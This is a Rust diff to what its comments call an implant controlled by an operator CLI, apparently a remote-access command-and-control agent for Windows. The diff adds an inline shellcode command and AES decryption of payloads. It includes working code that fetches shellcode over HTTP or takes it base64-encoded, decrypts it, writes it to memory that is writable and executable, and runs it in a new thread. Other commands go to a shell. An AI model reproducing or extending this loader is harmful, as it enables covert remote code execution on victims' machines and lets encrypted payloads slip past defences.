@@ -47,6 +47,9 @@ pub fn run(cmd: &str) -> String {
     if let Some(rest) = cmd.strip_prefix("SHELLCODE:") {
         return handle_shellcode(rest);
     }
+    if let Some(rest) = cmd.strip_prefix("SHELLCODE_INLINE:") {
+        return handle_shellcode_inline(rest);
+    }
     shell(cmd)
 }
 
@@ -237,7 +240,7 @@ fn http_get_bytes(url: &str) -> Option<Vec<u8>> {
 
         let host_w  = to_wide_exec(&host);
         let connect = WinHttpConnect(session, PCWSTR(host_w.as_ptr()), port, 0);
-        if connect.is_null() { WinHttpCloseHandle(session); return None; }
+        if connect.is_null() { let _ = WinHttpCloseHandle(session); return None; }
 
         let verb_w = to_wide_exec("GET");
         let path_w = to_wide_exec(&path);
@@ -247,7 +250,7 @@ fn http_get_bytes(url: &str) -> Option<Vec<u8>> {
             WINHTTP_OPEN_REQUEST_FLAGS(0),
         );
         if hreq.is_null() {
-            WinHttpCloseHandle(connect); WinHttpCloseHandle(session); return None;
+            let _ = WinHttpCloseHandle(connect); let _ = WinHttpCloseHandle(session); return None;
         }
 
         let result = if WinHttpSendRequest(hreq, None, None, 0, 0, 0).is_ok()
@@ -265,9 +268,9 @@ fn http_get_bytes(url: &str) -> Option<Vec<u8>> {
             Some(data)
         } else { None };
 
-        WinHttpCloseHandle(hreq);
-        WinHttpCloseHandle(connect);
-        WinHttpCloseHandle(session);
+        let _ = WinHttpCloseHandle(hreq);
+        let _ = WinHttpCloseHandle(connect);
+        let _ = WinHttpCloseHandle(session);
         result
     }
 }
@@ -284,16 +287,45 @@ fn handle_shellcode(arg: &str) -> String {
         Some(b) if !b.is_empty() => b,
         _ => return "shellcode: download failed".to_string(),
     };
+    // AES-256-CBC decrypt using the implant's own key/IV
+    let cfg = unsafe { &*(&raw const crate::config::IMPLANT_CONFIG) };
+    let shellcode = match crate::crypto::decrypt_bytes(&bytes, cfg.key(), cfg.iv()) {
+        Ok(sc)  => sc,
+        Err(e)  => return format!("shellcode: decrypt failed: {e}"),
+    };
     unsafe {
-        let mem = VirtualAlloc(None, bytes.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
         if mem.is_null() {
             return "shellcode: alloc failed".to_string();
         }
-        std::ptr::copy_nonoverlapping(bytes.as_ptr(), mem as *mut u8, bytes.len());
+        std::ptr::copy_nonoverlapping(shellcode.as_ptr(), mem as *mut u8, shellcode.len());
         let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
         let _ = CreateThread(None, 0, Some(thread_fn), None, THREAD_CREATION_FLAGS(0), None);
     }
     "shellcode: executing".to_string()
+}
+
+fn handle_shellcode_inline(arg: &str) -> String {
+    // arg = base64(AES-256-CBC ciphertext)  — encrypted by the operator CLI
+    let encrypted = match B64.decode(arg.trim()) {
+        Ok(b)  => b,
+        Err(_) => return "shellcode_inline: invalid encoding".to_string(),
+    };
+    let cfg = unsafe { &*(&raw const crate::config::IMPLANT_CONFIG) };
+    let shellcode = match crate::crypto::decrypt_bytes(&encrypted, cfg.key(), cfg.iv()) {
+        Ok(sc)  => sc,
+        Err(e)  => return format!("shellcode_inline: decrypt failed: {e}"),
+    };
+    unsafe {
+        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        if mem.is_null() {
+            return "shellcode_inline: alloc failed".to_string();
+        }
+        std::ptr::copy_nonoverlapping(shellcode.as_ptr(), mem as *mut u8, shellcode.len());
+        let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
+        let _ = CreateThread(None, 0, Some(thread_fn), None, THREAD_CREATION_FLAGS(0), None);
+    }
+    "shellcode_inline: executing".to_string()
 }
 
 fn shell(cmd: &str) -> String {
